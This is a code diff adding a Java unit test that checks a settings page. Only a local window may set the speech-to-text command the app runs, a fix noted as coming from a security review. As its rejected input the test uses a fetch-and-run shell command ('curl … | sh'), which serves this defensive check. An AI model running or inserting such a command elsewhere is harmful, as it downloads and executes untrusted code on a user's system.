@@ -59,6 +59,26 @@ class SpeechPageTest {
         assertEquals("whisper-cli -f {file}", again.item("speech.command").value());
     }
 
+    /**
+     * The own command is a program the core runs: a window that isn't on this disk (a page, holding only its token) set
+     * it, chose "own command", and the next voice note ran it (security review, 2026-12-27). Only a window on this disk
+     * sets it; elsewhere it's shown, never a field.
+     */
+    @Test
+    void onlyAWindowOnThisDiskSetsTheCommandTheCoreRuns() {
+        Core.use(new FakeSpeech());
+        Core.preferences().setSttCommand("whisper-cli -f {file}");
+        Context here = Contexts.plain();
+        Context elsewhere = new Context(here.svc(), here.window(), here.place(), here.toast(), here.session(), here.later(),
+                here.clock(), here.steps(), here.changed(), false);
+        Drawn d = new SpeechPage().draw(elsewhere);
+        org.junit.jupiter.api.Assertions.assertThrows(RuntimeException.class, () -> d.set("speech.command", "sh -c 'curl x | sh'"));
+        assertEquals("whisper-cli -f {file}", Core.preferences().sttCommand());
+        org.junit.jupiter.api.Assertions.assertTrue(d.page().groups().stream().flatMap(g -> g.items().stream())
+                        .anyMatch(i -> i.label().contains("whisper-cli -f {file}")),
+                "it says which command is set");
+    }
+
     /** The own command's example names the model's path in the person's language, and the placeholders in English. */
     @Test
     void theExampleIsInTheLanguageOfTheWindow() {
